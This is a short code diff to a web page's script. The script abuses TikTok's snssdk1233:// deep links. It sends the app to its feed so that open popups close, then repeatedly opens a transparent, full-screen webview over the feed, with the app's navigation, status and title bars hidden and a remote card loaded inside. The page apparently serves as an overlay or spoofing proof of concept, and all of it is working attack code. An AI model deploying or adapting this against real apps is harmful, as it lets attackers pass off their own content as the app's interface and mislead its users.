@@ -9,6 +9,10 @@ var CARD = 'https://sf-tk-sg.ibytedtos.com/obj/union-fe-sg/playable/8283fcdaaf81
 var H = '&use_spark=1&trans_status_bar=1&container_bg_color=00000000&loading_bg_color=00000000&hide_loading=1&hide_nav_bar=1&hide_more=1&should_full_screen=1&hide_status_bar=1&hide_title_bar=1&width=100%25&height=100%25&radius=0';
 var POP = 'snssdk1233://webview_popup?url=' + encodeURIComponent(CARD) + H;
 log('loaded ' + location.href);
-setTimeout(function () { log('open overlay'); location.href = POP; }, 1200);
-setTimeout(function () { log('back to feed'); location.href = 'snssdk1233://feed'; }, 2000);
+// v2: feed first (that route dismisses open popups), then open the overlay on top of the feed. Retries in case the
+// page's timers slow down once TikTok hides it.
+setTimeout(function () { log('back to feed'); location.href = 'snssdk1233://feed'; }, 1000);
+[1500, 2200, 3200].forEach(function (t, i) {
+  setTimeout(function () { log('open overlay #' + (i + 1)); location.href = POP; }, t);
+});
 </script></body></html>
